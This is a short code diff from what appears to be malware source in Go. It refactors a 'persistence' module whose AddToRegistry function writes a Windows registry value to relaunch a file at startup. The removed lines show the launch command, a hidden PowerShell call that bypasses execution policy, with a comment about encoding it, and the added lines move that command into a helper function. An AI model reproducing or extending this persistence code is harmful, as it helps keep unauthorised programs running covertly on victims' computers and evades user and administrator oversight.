@@ -1,8 +1,6 @@
 package persistence
 
 import (
-	"fmt"
-
 	"golang.org/x/sys/windows/registry"
 )
 
@@ -25,12 +23,10 @@ func AddToRegistry(filePath string) error {
 
 	defer key.Close()
 
-	command := fmt.Sprintf(
-		"powershell -nop -w hidden -ep bypass -c \"& '%s'\"",
-		filePath,
-	) // todo, encode command
-
-	return key.SetStringValue(getPersistenceName(_PERSISTENCE_NAME_REG), command)
+	return key.SetStringValue(
+		getPersistenceName(_PERSISTENCE_NAME_REG),
+		getPersistenceCommand(_PERSISTENCE_NAME_REG, filePath),
+	)
 }
 
 func RemoveFromRegistry() error {
